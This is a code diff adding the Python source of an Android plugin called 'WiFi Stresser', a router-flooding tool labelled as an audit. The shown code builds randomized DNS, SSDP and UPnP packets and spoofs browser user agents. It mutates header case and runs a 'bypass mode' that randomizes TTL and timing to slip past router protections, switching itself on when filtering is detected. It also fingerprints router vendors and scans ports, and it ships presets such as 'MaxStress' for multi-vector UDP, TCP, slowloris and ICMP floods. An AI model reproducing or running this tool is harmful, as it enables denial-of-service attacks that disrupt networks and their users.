+        ("Macintosh; Intel Mac OS X 10_15_7", "chrome"), ("Macintosh; Intel Mac OS X 10_15_7", "safari"),
+        ("X11; Linux x86_64", "chrome"), ("X11; Linux x86_64", "firefox"),
+        (f"Linux; Android {random.randint(11, 15)}; {random.choice(models)}", "mobile_chrome"),
+        (f"iPhone; CPU iPhone OS {random.randint(16, 18)}_{random.randint(0, 5)} like Mac OS X", "mobile_safari"),
+    ]
+    plat, br = random.choice(plats)
+    cv = f"{random.randint(120, 138)}.0.{random.randint(1000, 6999)}.{random.randint(10, 199)}"
+    fv = f"{random.randint(120, 136)}.0"
+    sv = f"{random.randint(16, 18)}.{random.randint(0, 5)}"
+    if br == "chrome":
+        return f"Mozilla/5.0 ({plat}) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{cv} Safari/537.36"
+    if br == "firefox":
+        return f"Mozilla/5.0 ({plat}; rv:{fv}) Gecko/20100101 Firefox/{fv}"
+    if br == "safari":
+        return f"Mozilla/5.0 ({plat}) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/{sv} Safari/537.36"
+    if br == "mobile_chrome":
+        return f"Mozilla/5.0 ({plat}) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{cv} Mobile Safari/537.36"
+    return f"Mozilla/5.0 ({plat}) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/{sv} Mobile/15E148 Safari/604.1"
+
+
+def build_random_dns_query():
+    hdr = os.urandom(2) + b"\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00"
+    if random.random() < 0.4:
+        d = random.choice(REAL_DOMAINS)
+        t = random.choice(TLD_LIST)
+        qname = bytes([len(d)]) + d + bytes([len(t)]) + t + b"\x00"
+        qtype = random.choice([b"\x00\x01", b"\x00\x1c", b"\x00\x0f"])
+    else:
+        s = "".join(random.choices("abcdefghijklmnopqrstuvwxyz0123456789", k=8)).encode()
+        t = random.choice(TLD_LIST)
+        qname = bytes([len(s)]) + s + bytes([len(t)]) + t + b"\x00"
+        qtype = random.choice([b"\x00\x01", b"\x00\x1c", b"\x00\x0c", b"\x00\x0f", b"\x00\x10", b"\x00\xff"])
+    return hdr + qname + qtype + b"\x00\x01"
+
+
+def build_upnp_soap_payload(gateway_ip):
+    body = ('<?xml version="1.0"?>\r\n'
+            '<s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/" '
+            's:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">\r\n'
+            '<s:Body>\r\n<u:GetStatusInfo xmlns:u="urn:schemas-upnp-org:service:WANIPConnection:1">\r\n'
+            '</u:GetStatusInfo>\r\n</s:Body>\r\n</s:Envelope>\r\n')
+    return (f"POST /ctl/IPConn HTTP/1.1\r\nHost: {gateway_ip}:1900\r\n"
+            f"User-Agent: {generate_random_user_agent()}\r\n"
+            f'SOAPAction: "urn:schemas-upnp-org:service:WANIPConnection:1#GetStatusInfo"\r\n'
+            f'Content-Type: text/xml; charset="utf-8"\r\nContent-Length: {len(body)}\r\n'
+            f"Connection: close\r\n\r\n{body}").encode()
+
+
+def build_ssdp_msearch(gateway_ip):
+    st = random.choice(["ssdp:all", "upnp:rootdevice",
+                        "urn:schemas-upnp-org:device:InternetGatewayDevice:1",
+                        "urn:schemas-upnp-org:service:WANIPConnection:1",
+                        "urn:schemas-upnp-org:service:WANCommonInterfaceConfig:1"])
+    return (f"M-SEARCH * HTTP/1.1\r\nHost: {gateway_ip}:1900\r\nMan: \"ssdp:discover\"\r\n"
+            f"ST: {st}\r\nMX: {random.randint(1, 5)}\r\n"
+            f"User-Agent: {generate_random_user_agent()}\r\nConnection: close\r\n\r\n").encode()
+
+
+def mutate_header_case(line):
+    out = []
+    for ch in line:
+        if ch.isalpha() and random.random() < 0.35:
+            out.append(ch.upper() if ch.islower() else ch.lower())
+        else:
+            out.append(ch)
+    return "".join(out)
+
+
+def chunk_rows(ui, items, per=2):
+    rows = []
+    for i in range(0, len(items), per):
+        rows.append(ui.row(items[i:i + per], spacing=6, fill_max_width=True))
+    return rows
+
+
+class WiFiStresser(BasePlugin):
+    def on_plugin_load(self):
+        self.add_module(title="WiFi Stresser v4.2.0",
+                        description="L4/L7/L2/UPnP/SSDP/DNS/Bypass 5.1 audit · final",
+                        icon="wifi_off", screen="main", section="PLUGINS")
+        self.lang = self.get_setting("lang", "ru")
+        if self.lang not in I18N:
+            self.lang = "ru"
+        self.running = False
+        self.stop_flag = False
+        self._run_id = 0
+        self.threads = []
+        self.sockets = []
+        self.sockets_lock = threading.Lock()
+        self.stats_lock = threading.Lock()
+        self._stress_lock = threading.Lock()
+        self._threads_lock = threading.Lock()
+        self._sock_ids_lock = threading.Lock()
+        self._sock_ids = set()
+        self.stats = {"http": 0, "connect": 0, "hold": 0, "udp": 0, "upnp": 0,
+                      "ssdp": 0, "dns": 0, "l2": 0, "slowread": 0, "icmp": 0}
+        self.fails = {k: 0 for k in self.stats}
+        self.pps = 0
+        self.pps_history = []
+        self.time_left = 0
+        self._ping_key = "ping_idle"
+        self._ping_args = {}
+        self._vit_key = "vit_idle"
+        self._vit_args = {}
+        self.vitality_status = self.L("vit_idle")
+        self._is_pinging = False
+        self._is_scanning_ports = False
+        self._is_fingerprinting = False
+        self._priv_refreshing = False
+        self._priv_checked_at = 0.0
+        self._shizuku_service = False
+        self._shizuku_perm = False
+        self._last_l2_time = 0.0
+        self._last_l2_ok_time = 0.0
+        self._l2_throttle_until = 0.0
+        self._shell_diag = ""
+        self._shell_via = ""
+        self._subnet_warned = False
+        self.generated_report_text = ""
+        self.scan_results = []
+        self.logs = []
+        self.logs_lock = threading.Lock()
+        self.router_vendor = "__unknown__"
+        self.router_fingerprinted = False
+        self.session_history = self.get_setting("session_history", [])
+        if isinstance(self.session_history, str):
+            try:
+                self.session_history = json.loads(self.session_history)
+            except Exception:
+                self.session_history = []
+        if not isinstance(self.session_history, list):
+            self.session_history = []
+        self.custom_presets = self.get_setting("custom_presets", [])
+        if isinstance(self.custom_presets, str):
+            try:
+                self.custom_presets = json.loads(self.custom_presets)
+            except Exception:
+                self.custom_presets = []
+        if not isinstance(self.custom_presets, list):
+            self.custom_presets = []
+        self.custom_presets = [p for p in self.custom_presets if isinstance(p, dict) and p.get("name")][:PRESET_MAX]
+        self._preset_draft = None
+        self._edit_index = -1
+        self._limit_u_str = "1024"
+        self._limit_t_str = "512"
+        self.gateway = self.get_setting("gateway", "192.168.1.1")
+        self.port = int(self.get_setting("port", 80))
+        self.udp_threads = int(self.get_setting("udp_threads", 256))
+        self.tcp_threads = int(self.get_setting("tcp_threads", 32))
+        self.duration = int(self.get_setting("duration", 60))
+        self.method = self.get_setting("method", "UDP")
+        self.active_preset = self.get_setting("active_preset", "Custom")
+        self.throttle_ignore = bool(self.get_setting("throttle_ignore", False))
+        self.bypass_mode = bool(self.get_setting("bypass_mode", False))
+        for k in MIX_KEYS:
+            setattr(self, "mixed_" + k, bool(self.get_setting("mixed_" + k, True)))
+        self._cached_root = False
+        self._cached_shizuku = False
+        soft = 1024
+        if resource is not None:
+            try:
+                soft, _hard = resource.getrlimit(resource.RLIMIT_NOFILE)
+                if soft <= 0 or soft > 1000000:
+                    soft = 1024
+            except Exception:
+                soft = 1024
+        self._sock_ceiling = max(64, int(soft) - FD_HEADROOM)
+        self._sock_sem = threading.BoundedSemaphore(self._sock_ceiling)
+        self.custom_max_udp = int(self.get_setting("custom_max_udp", 1024))
+        self.custom_max_tcp = int(self.get_setting("custom_max_tcp", 512))
+        self._clamp_custom_limits(persist=True)
+        self._register_settings()
+        threading.Thread(target=self._cache_privileges, daemon=True).start()
+        self._init_auto_gateway()
+
+    def _verified_max_udp(self):
+        return max(16, min(HARD_MAX_UDP, self._sock_ceiling))
+
+    def _verified_max_tcp(self):
+        return max(4, min(HARD_MAX_TCP, self._sock_ceiling))
+
+    def _clamp_custom_limits(self, persist=False):
+        vu, vt = self._verified_max_udp(), self._verified_max_tcp()
+        u = max(16, min(self.custom_max_udp, vu))
+        t = max(4, min(self.custom_max_tcp, vt))
+        changed = (u != self.custom_max_udp) or (t != self.custom_max_tcp)
+        self.custom_max_udp, self.custom_max_tcp = u, t
+        self.udp_threads = min(self.udp_threads, u)
+        self.tcp_threads = min(self.tcp_threads, t)
+        if persist and changed:
+            self.set_setting("custom_max_udp", u)
+            self.set_setting("custom_max_tcp", t)
+        return changed
+
+    def _get_max_limits(self):
+        return (self.custom_max_udp, self.custom_max_tcp)
+
+    def L(self, key, **fmt):
+        d = I18N.get(self.lang, I18N["ru"])
+        s = d.get(key) or I18N["ru"].get(key) or key
+        if fmt:
+            try:
+                s = s.format(**fmt)
+            except Exception:
+                pass
+        return s
+
+    def _set_lang(self, lang):
+        if lang == self.lang or lang not in I18N:
+            return
+        self.lang = lang
+        self.set_setting("lang", lang)
+        self._register_settings()
+        self.vitality_status = self.L(self._vit_key, **self._vit_args)
+        self.refresh()
+
+    def _register_settings(self):
+        mu, mt = self._get_max_limits()
+        self.api.registerSettings("WiFi Stresser", json.dumps([
+            {"type": "slider", "key": "udp_threads", "title": self.L("set_udp"),
+             "min": 16, "max": mu, "default": 256, "steps": max(1, mu - 16)},
+            {"type": "slider", "key": "tcp_threads", "title": self.L("set_tcp"),
+             "min": 4, "max": mt, "default": 32, "steps": max(1, mt - 4)},
+            {"type": "switch", "key": "throttle_ignore", "title": self.L("set_thr"),
+             "subtitle": self.L("set_thr_sub"), "default": False},
+            {"type": "nav", "title": self.L("nav_limit"), "icon": "tune", "screen": "limit"}]), 10)
+
+    def _ping_display(self):
+        return self.L(self._ping_key, **self._ping_args)
+
+    def _set_ping(self, key, **fmt):
+        self._ping_key = key
+        self._ping_args = fmt
+
+    def _set_vitality(self, key, **fmt):
+        self._vit_key = key
+        self._vit_args = fmt
+        self.vitality_status = self.L(key, **fmt)
+
+    def _vit_display(self):
+        return self.L(self._vit_key, **self._vit_args)
+
+    def _vendor_display(self):
+        v = self.router_vendor
+        if v == "__unknown__":
+            return self.L("vendor_unknown")
+        if v == "__timeout__":
+            return self.L("vendor_timeout")
+        if isinstance(v, str) and v.startswith("__err__:"):
+            return self.L("vendor_err", e=v.split(":", 2)[-1])
+        return v
+
+    def _new_socket(self, family=socket.AF_INET, stype=socket.SOCK_STREAM):
+        if not self._sock_sem.acquire(blocking=False):
+            return None
+        try:
+            s = socket.socket(family, stype)
+        except Exception:
+            self._sock_sem.release()
+            raise
+        with self._sock_ids_lock:
+            self._sock_ids.add(id(s))
+        return s
+
+    def _adopt_socket(self, old, new):
+        with self._sock_ids_lock:
+            if id(old) in self._sock_ids:
+                self._sock_ids.discard(id(old))
+                self._sock_ids.add(id(new))
+
+    def _parse_exec_result(self, res):
+        self._shell_via = ""
+        if res is None:
+            return False, ""
+        if isinstance(res, dict):
+            p = res
+        else:
+            text = str(res)
+            try:
+                p = json.loads(text)
+            except Exception:
+                p = None
+            if not isinstance(p, dict):
+                if "uid=" in text.strip().lower():
+                    return True, text
+                return False, text
+        ok = bool(p.get("ok", False)) and int(p.get("code", -1)) == 0
+        out = str(p.get("out", "") or "")
+        err = str(p.get("err", "") or "")
+        self._shell_via = str(p.get("via", "") or "")
+        return ok, (out if out else err)
+
+    def _exec_shell(self, cmd):
+        fn = self.shizuku if self.has_shizuku else self.root
+        for attempt in range(2):
+            try:
+                ok, out = self._parse_exec_result(fn(cmd))
+                if ok or attempt == 1:
+                    return ok, out
+                low = out.lower()
+                if any(x in low for x in ("dead object", "binder", "transaction", "remoteexception", "broken pipe")):
+                    time.sleep(0.2)
+                    continue
+                return ok, out
+            except Exception as e:
+                if attempt == 1:
+                    return False, str(e)
+                time.sleep(0.2)
+        return False, ""
+
+    def _cache_privileges(self):
+        self._shizuku_service = False
+        self._shizuku_perm = False
+        root_ok = False
+        try:
+            ok, out = self._parse_exec_result(self.root("id"))
+            if ok and "uid=0" in out.strip().lower():
+                root_ok = True
+        except Exception:
+            pass
+        self._cached_root = root_ok
+        sh_ok = False
+        try:
+            dev = self.api.getDevice()
+            avail = perm = False
+            try:
+                avail = bool(dev.shizukuAvailable())
+            except Exception:
+                pass
+            try:
+                perm = bool(dev.shizukuHasPermission())
+            except Exception:
+                pass
+            self._shizuku_service = avail
+            self._shizuku_perm = perm
+            if avail and perm:
+                sh_ok = True
+            elif avail:
+                ok, out = self._parse_exec_result(self.shizuku("id"))
+                low = out.strip().lower()
+                if ok and ("uid=2000" in low or "uid=0" in low):
+                    sh_ok = True
+                    self._shizuku_perm = True
+        except Exception:
+            pass
+        self._cached_shizuku = sh_ok
+        self._priv_checked_at = time.monotonic()
+
+    def _refresh_privileges_async(self, silent=True):
+        if self._priv_refreshing:
+            return
+        self._priv_refreshing = True
+        prev = self._cached_shizuku
+
+        def work():
+            try:
+                self._cache_privileges()
+                if not silent:
+                    self.toast(self.L("t_priv", s="OK" if self._cached_shizuku else "X",
+                                      r="OK" if self._cached_root else "X"))
+                elif self._cached_shizuku and not prev:
+                    self.toast(self.L("t_shizuku_ok"))
+            finally:
+                self._priv_refreshing = False
+                self.refresh()
+        threading.Thread(target=work, daemon=True).start()
+
+    def _request_shizuku_permission(self):
+        try:
+            self.api.getDevice().shizukuRequestPermission()
+            self._log(self.L("l_shizuku_ask"), "INFO")
+            self.toast(self.L("t_shizuku_ask"))
+            threading.Timer(3.0, lambda: self._refresh_privileges_async(silent=True)).start()
+        except Exception:
+            self.toast(self.L("t_shizuku_fail"))
+
+    @property
+    def has_root(self):
+        return self._cached_root
+
+    @property
+    def has_shizuku(self):
+        return self._cached_shizuku
+
+    def _log(self, text, level="INFO"):
+        icons = {"INFO": "ℹ️", "WARN": "⚠️", "ERR": "❌", "OK": "✅",
+                 "HEALTH": "🩺", "BYPASS": "⚡", "SCAN": "🔍", "FINGERPRINT": "🎯"}
+        with self.logs_lock:
+            self.logs.append(f"[{time.strftime('%H:%M:%S')}] {icons.get(level, '🔹')} {text}")
+            if len(self.logs) > 50:
+                self.logs.pop(0)
+
+    def _clear_logs(self):
+        with self.logs_lock:
+            self.logs.clear()
+        self.refresh()
+
+    def _fail_key(self, m):
+        low = m.lower().replace(" (mixed)", "").replace("_init", "").strip()
+        mapping = {"udp": "udp", "dns": "dns", "ssdp": "ssdp", "upnp": "upnp",
+                   "http": "http", "connect": "connect", "hold": "hold",
+                   "slowloris": "hold", "slowbody": "hold", "slowread": "slowread",
+                   "icmp": "icmp", "l2": "l2", "threadspawn": "udp"}
+        for k, v in mapping.items():
+            if low.startswith(k):
+                return v
+        return "udp"
+
+    def _record_error(self, m, e):
+        s = str(e)
+        t = type(e).__name__
+        if "ECONNREFUSED" in s or "Connection refused" in s:
+            d = self.L("err_refused", m=m)
+        elif "ETIMEDOUT" in s or "timed out" in s:
+            d = self.L("err_timeout", m=m)
+        elif "ENETUNREACH" in s or "Network is unreachable" in s:
+            d = self.L("err_unreach", m=m)
+        elif "EMFILE" in s or "Too many open files" in s:
+            d = self.L("err_emfile", m=m)
+        elif "ENOBUFS" in s or "No buffer space" in s:
+            d = self.L("err_enobufs", m=m)
+        elif "EPIPE" in s or "Broken pipe" in s:
+            d = self.L("err_epipe", m=m)
+        else:
+            d = self.L("err_generic", m=m, t=t, e=s[:35])
+        key = self._fail_key(m)
+        with self.stats_lock:
+            self.fails[key] = self.fails.get(key, 0) + 1
+        self._log(d, "ERR")
+
+    def _safe_close_socket(self, sock):
+        if not sock:
+            return
+        try:
+            if sock.type == socket.SOCK_STREAM:
+                sock.setsockopt(socket.SOL_SOCKET, socket.SO_LINGER, struct.pack('ii', 1, 0))
+        except Exception:
+            pass
+        try:
+            sock.close()
+        except Exception:
+            pass
+        with self._sock_ids_lock:
+            if id(sock) in self._sock_ids:
+                self._sock_ids.discard(id(sock))
+                try:
+                    self._sock_sem.release()
+                except ValueError:
+                    pass
+
+    def _track_socket(self, sock):
+        with self.sockets_lock:
+            self.sockets.append(sock)
+
+    def _untrack_socket(self, sock):
+        with self.sockets_lock:
+            if sock in self.sockets:
+                self.sockets.remove(sock)
+
+    def _harden_socket(self, sock):
+        if not self.bypass_mode or sock is None:
+            return
+        try:
+            sock.setsockopt(socket.IPPROTO_IP, socket.IP_TTL, random.choice([64, 128, 255]))
+        except Exception:
+            pass
+        try:
+            sock.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, random.choice([0, 1]))
+        except Exception:
+            pass
+
+    def _bypass_jitter(self):
+        if self.bypass_mode:
+            time.sleep(random.uniform(0.0, BYPASS_JITTER_MAX))
+
+    def _route_gateway(self):
+        if not (self.has_root or self.has_shizuku):
+            return None
+        ok, out = self._exec_shell("ip route")
+        if not ok or not out:
+            return None
+        for line in out.splitlines():
+            line = line.strip()
+            if line.startswith("default via "):
+                parts = line.split()
+                if len(parts) >= 3 and is_valid_ip(parts[2]):
+                    return parts[2]
+        m = re.search(r"default\s+via\s+(\d{1,3}(?:\.\d{1,3}){3})", out)
+        if m and is_valid_ip(m.group(1)):
+            return m.group(1)
+        return None
+
+    def _probe_gateway(self, ip):
+        base = ip.rsplit(".", 1)[0]
+        for suf in ("1", "254"):
+            for p in (80, 443, 8080):
+                s = None
+                try:
+                    s = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+                    if s is None:
+                        return None
+                    s.settimeout(0.35)
+                    if s.connect_ex((base + "." + suf, p)) == 0:
+                        return base + "." + suf
+                except Exception:
+                    pass
+                finally:
+                    self._safe_close_socket(s)
+        return None
+
+    def _subnet_mismatch(self, ip):
+        if not ip or ip == "—" or ip.startswith("198.18."):
+            return False
+        if not is_valid_ip(ip) or not is_valid_ip(self.gateway):
+            return False
+        return ip.rsplit(".", 1)[0] != self.gateway.rsplit(".", 1)[0]
+
+    def _fingerprint_router(self):
+        if self._is_fingerprinting:
+            return
+        if not is_valid_ip(self.gateway):
+            self.toast(self.L("t_ip_bad"))
+            return
+        self._is_fingerprinting = True
+        self._set_ping("fp_running")
+        self.refresh()
+        vendor = "__unknown__"
+        extra = ""
+        ports = []
+        for p in (self.port, 80, 443, 8080):
+            if p not in ports:
+                ports.append(p)
+        try:
+            for p in ports:
+                sock = None
+                try:
+                    sock = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+                    if sock is None:
+                        continue
+                    sock.settimeout(2.5)
+                    sock.connect((self.gateway.strip(), p))
+                    if p == 443 and _ssl is not None:
+                        try:
+                            ctx = _ssl.create_default_context()
+                            ctx.check_hostname = False
+                            ctx.verify_mode = _ssl.CERT_NONE
+                            raw = sock
+                            sock = ctx.wrap_socket(raw, server_hostname=self.gateway.strip())
+                            self._adopt_socket(raw, sock)
+                            sock.settimeout(2.5)
+                        except Exception:
+                            self._safe_close_socket(sock)
+                            continue
+                    sock.send(f"GET / HTTP/1.0\r\nHost: {self.gateway}\r\nUser-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)\r\nConnection: close\r\n\r\n".encode())
+                    resp = b""
+                    while True:
+                        try:
+                            c = sock.recv(4096)
+                            if not c:
+                                break
+                            resp += c
+                            if len(resp) > 32768:
+                                break
+                        except Exception:
+                            break
+                    txt = resp.decode('utf-8', errors='ignore')
+                    low = txt.lower()
+                    for vn, sigs in VENDOR_SIGNATURES:
+                        if any(s in low for s in sigs):
+                            vendor = vn
+                            break
+                    m = re.search(r'server:\s*([^\r\n]+)', txt, re.IGNORECASE)
+                    if m:
+                        extra = m.group(1).strip()[:50]
+                    r = re.search(r'realm="([^"]+)"', txt, re.IGNORECASE)
+                    if r and vendor == "__unknown__":
+                        vendor = f"Custom ({r.group(1)[:30]})"
+                    t = re.search(r'<title[^>]*>([^<]+)</title>', txt, re.IGNORECASE)
+                    if t and vendor == "__unknown__":
+                        title = t.group(1).strip().lower()
+                        for vn, sigs in VENDOR_SIGNATURES:
+                            if any(s in title for s in sigs):
+                                vendor = vn
+                                break
+                    if vendor != "__unknown__":
+                        break
+                except socket.timeout:
+                    if vendor == "__unknown__":
+                        vendor = "__timeout__"
+                except Exception as e:
+                    if vendor == "__unknown__":
+                        vendor = f"__err__:{type(e).__name__}"
+                finally:
+                    self._safe_close_socket(sock)
+        finally:
+            self._is_fingerprinting = False
+        self.router_vendor = vendor
+        self.router_fingerprinted = True
+        disp = self._vendor_display()
+        self._log(self.L("l_fp", v=disp) + (f" · Server: {extra}" if extra else ""), "FINGERPRINT")
+        self._set_ping("vendor_lbl", v=disp)
+        self.toast(f"🎭 {disp}")
+        self.refresh()
+        return vendor
+
+    def _ui_and_timer_loop(self):
+        rid = self._run_id
+        last_total = 0
+        last_time = time.monotonic()
+        acc = 0.0
+        while self.running and not self.stop_flag and self._run_id == rid:
+            time.sleep(0.4)
+            now = time.monotonic()
+            dt = now - last_time
+            last_time = now
+            with self.stats_lock:
+                cur = sum(self.stats.values())
+            if dt > 0:
+                self.pps = max(0, int((cur - last_total) / dt))
+                last_total = cur
+                self.pps_history.append(self.pps)
+                if len(self.pps_history) > 30:
+                    self.pps_history.pop(0)
+            if self.duration > 0:
+                acc += dt
+                if acc >= 1.0:
+                    dec = int(acc)
+                    self.time_left = max(0, self.time_left - dec)
+                    acc -= dec
+                    if self.time_left <= 0:
+                        threading.Thread(target=self._stop_stress, daemon=True).start()
+                        break
+            self.refresh()
+
+    def _vitality_monitor_loop(self):
+        rid = self._run_id
+        time.sleep(3.0)
+        while self.running and not self.stop_flag and self._run_id == rid:
+            th, tp = self.gateway.strip(), self.port
+            tok = 0
+            lat = []
+            for _ in range(3):
+                if self.stop_flag:
+                    break
+                s = None
+                try:
+                    t0 = time.monotonic()
+                    s = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+                    if s is None:
+                        break
+                    s.settimeout(0.8)
+                    s.connect((th, tp))
+                    lat.append((time.monotonic() - t0) * 1000)
+                    tok += 1
+                except Exception:
+                    pass
+                finally:
+                    self._safe_close_socket(s)
+                time.sleep(0.15)
+            dok = 0
+            ds = None
+            try:
+                ds = self._new_socket(socket.AF_INET, socket.SOCK_DGRAM)
+                if ds is not None:
+                    ds.settimeout(0.8)
+                    ds.sendto(build_random_dns_query(), (th, 53))
+                    ds.recvfrom(512)
+                    dok = 1
+            except Exception:
+                pass
+            finally:
+                self._safe_close_socket(ds)
+            shell_ok = False
+            if self.has_root or self.has_shizuku:
+                ok, _out = self._exec_shell(f"ping -c 1 -W 1 {shlex.quote(th)}")
+                shell_ok = ok
+            recent_l2 = (time.monotonic() - self._last_l2_ok_time) < 6.0
+            if tok == 0 and dok > 0:
+                self._set_vitality("vit_protect")
+                lvl = "HEALTH"
+                if not self.bypass_mode:
+                    self.bypass_mode = True
+                    self.set_setting("bypass_mode", True)
+                    self._log(self.L("l_bypass_auto"), "BYPASS")
+            elif tok == 0 and dok == 0 and shell_ok:
+                self._set_vitality("vit_filter")
+                lvl = "HEALTH"
+                if not self.bypass_mode:
+                    self.bypass_mode = True
+                    self.set_setting("bypass_mode", True)
+                    self._log(self.L("l_bypass_auto"), "BYPASS")
+            elif tok == 0 and dok == 0 and not shell_ok and recent_l2 and self.mixed_l2:
+                self._set_vitality("vit_selfjam")
+                lvl = "WARN"
+            elif tok == 0 and dok == 0:
+                self._set_vitality("vit_dead")
+                lvl = "ERR"
+            else:
+                avg = round(sum(lat) / len(lat), 1) if lat else 0.0
+                loss = int(((3 - tok) / 3) * 100)
+                if loss == 0 and avg < 35:
+                    self._set_vitality("vit_good", ms=avg)
+                    lvl = "OK"
+                elif loss == 0 and avg < 120:
+                    self._set_vitality("vit_lag", ms=avg)
+                    lvl = "WARN"
+                else:
+                    self._set_vitality("vit_over", ms=avg, loss=loss)
+                    lvl = "WARN"
+            self._log(self.L("l_vit", s=self._vit_display()), lvl)
+            self.refresh()
+            for _ in range(15):
+                if not self.running or self.stop_flag or self._run_id != rid:
+                    break
+                time.sleep(1.0)
+
+    def _run_port_scan(self):
+        if self._is_scanning_ports:
+            return
+        if not is_valid_ip(self.gateway):
+            self.toast(self.L("t_ip_bad"))
+            return
+        self._is_scanning_ports = True
+        self.scan_results = []
+        self._log(self.L("l_scan", g=self.gateway), "SCAN")
+        self.toast(self.L("scan_running"))
+        self.refresh()
+        threading.Thread(target=self._async_port_scan_worker, daemon=True).start()
+
+    def _async_port_scan_worker(self):
+        th = self.gateway.strip()
+        openp = []
+        for p, n in COMMON_AUDIT_PORTS:
+            s = None
+            try:
+                t0 = time.monotonic()
+                s = self._new_socket(socket.AF_INET, socket.SOCK_STREAM)
+                if s is None:
+                    continue
+                s.settimeout(0.6)
+                if s.connect_ex((th, p)) == 0:
+                    openp.append((p, n, round((time.monotonic() - t0) * 1000, 1)))
+            except Exception:
+                pass
+            finally:
+                self._safe_close_socket(s)
+        self._is_scanning_ports = False
+        self.scan_results = openp
+        if openp:
+            best = sorted(openp, key=lambda x: x[2])[0]
+            self._log(self.L("l_scan_ok", p=", ".join([f"{p} ({n}, {l}ms)" for p, n, l in openp])), "OK")
+            self.port = best[0]
+            self.set_setting("port", best[0])
+            self.toast(self.L("scan_best", p=best[0], n=best[1], ms=best[2]))
+        else:
+            self._log(self.L("l_scan_none"), "WARN")
+            self.toast(self.L("scan_none"))
+        self.refresh()
+
+    def _apply_preset(self, name):
+        self.active_preset = name
+        self.set_setting("active_preset", name)
+        if name == "Standard":
+            self.method = "HTTP"
+            self.tcp_threads = 64
+            self.bypass_mode = False
+            self.port = 80
+            self.toast(self.L("pre_standard"))
+        elif name == "Keenetic":
+            self.method = "Mixed"
+            self.udp_threads = 128
+            self.tcp_threads = 24
+            self.bypass_mode = True
+            self.port = 53
+            for k in MIX_KEYS:
+                setattr(self, "mixed_" + k, True)
+            self.toast(self.L("pre_keenetic"))
+        elif name == "Radio":
+            self.method = "L2 (Root)" if (self.has_root or self.has_shizuku) else "UDP"
+            self.udp_threads = 512
+            self.bypass_mode = True
+            self.toast(self.L("pre_radio"))
+        elif name == "MaxStress":
+            self.method = "Mixed"
+            self.udp_threads = 512
+            self.tcp_threads = 64
+            self.bypass_mode = True
+            for k in MIX_KEYS:
+                setattr(self, "mixed_" + k, True)
+            self.toast(self.L("pre_max"))
+        self._persist_run_config()
+        self.refresh()
+
+    def _persist_run_config(self):
+        for k, v in [("method", self.method), ("udp_threads", self.udp_threads),
+                     ("tcp_threads", self.tcp_threads), ("bypass_mode", self.bypass_mode), ("port", self.port)]:
+            self.set_setting(k, v)
+        for k in MIX_KEYS:
+            self.set_setting("mixed_" + k, getattr(self, "mixed_" + k))
+
+    def _apply_custom_preset(self, p):
+        mu, mt = self._get_max_limits()
+        self.method = p.get("method", "Mixed")
+        if self.method in ("ICMP", "L2 (Root)") and not (self.has_root or self.has_shizuku):
+            self.toast(self.L("t_need_l2") if self.method == "L2 (Root)" else self.L("t_need_icmp"))
+            self.method = "UDP"
+        self.udp_threads = max(16, min(int(p.get("udp", 256)), mu))
+        self.tcp_threads = max(4, min(int(p.get("tcp", 32)), mt))
+        self.bypass_mode = bool(p.get("bypass", True))
+        self.port = max(1, min(int(p.get("port", 80)), 65535))
+        mix = p.get("mix", {}) or {}
+        for k in MIX_KEYS:
+            setattr(self, "mixed_" + k, bool(mix.get(k, True)))
+        self.active_preset = "Custom:" + str(p.get("name", "?"))
+        self.set_setting("active_preset", self.active_preset)
+        self._persist_run_config()
+        self.toast(self.L("cust_applied", n=p.get("name", "?")))
+        self.refresh()
+
+    def _save_session(self, peak_override=None):
+        with self.stats_lock:
+            total = sum(self.stats.values())
+            fails_copy = dict(self.fails)
+        peak = peak_override if peak_override is not None else (max(self.pps_history) if self.pps_history else self.pps)
+        self.session_history.insert(0, {
+            "timestamp": time.strftime("%Y-%m-%d %H:%M:%S"), "gateway": self.gateway,
+            "port": self.port, "vendor": self._vendor_display(), "method": self.method,
+            "preset": self.active_preset, "total_packets": total, "peak_pps": peak,
+            "vitality": self._vit_display(), "fails": fails_copy})
+        self.session_history = self.session_history[:10]
+        self.set_setting("session_history", json.dumps(self.session_history))
+
+    def _export_audit_report(self):
+        with self.stats_lock:
+            total = sum(self.stats.values())
+            sc = dict(self.stats)
+            fc = dict(self.fails)
+        dur = f"{self.duration}s" if self.duration > 0 else "inf"
+        peak = max(self.pps_history) if self.pps_history else self.pps
+        lines = [
+            "=== WI-FI AUDIT REPORT (WiFi Stresser v4.2.0 final) ===", f"Author: {__author__}",
+            f"Target: {self.gateway}:{self.port}", f"Vendor: {self._vendor_display()}",
+            f"Method: {self.method} (Preset: {self.active_preset})",
+            f"Threads: UDP {self.udp_threads} / TCP {self.tcp_threads} | Duration: {dur}",
+            f"Limits: UDP max {self.custom_max_udp} / TCP max {self.custom_max_tcp}",
+            f"Bypass: {'5.1 ON' if self.bypass_mode else 'OFF'}", f"Vitality: {self._vit_display()}",
+            f"Total packets: {total}", f"Peak PPS: ~{peak}", "--- Vectors ---"]
+        lines += [f"{k.upper()}: {v}" for k, v in sc.items()]
+        denied = [f"DENIED {k.upper()}: {v}" for k, v in fc.items() if v]
+        if denied:
+            lines += ["--- Denied ---"] + denied
+        if self._shell_via:
+            lines.append(f"Shell via: {self._shell_via}")
+        lines.append("==================================================")
+        self.generated_report_text = "\n".join(lines)
+        exp = "/sdcard/Download"
+        try:
+            from com.chaquo.python import Python
+            from android.os import Environment
+            d = Python.getPlatform().getApplication().getExternalFilesDir(Environment.DIRECTORY_DOWNLOADS)
+            if d:
+                if not d.exists():
+                    d.mkdirs()
+                exp = d.getAbsolutePath()
+        except Exception:
+            pass
+        try:
+            ts = time.strftime("%Y%m%d_%H%M%S")
+            data = {"version": "4.2.0", "gateway": self.gateway, "port": self.port,
+                    "vendor": self._vendor_display(), "method": self.method,
+                    "preset": self.active_preset, "bypass_mode": self.bypass_mode,
+                    "custom_max_udp": self.custom_max_udp, "custom_max_tcp": self.custom_max_tcp,
+                    "total_packets": total, "peak_pps": peak, "stats": sc, "fails": fc,
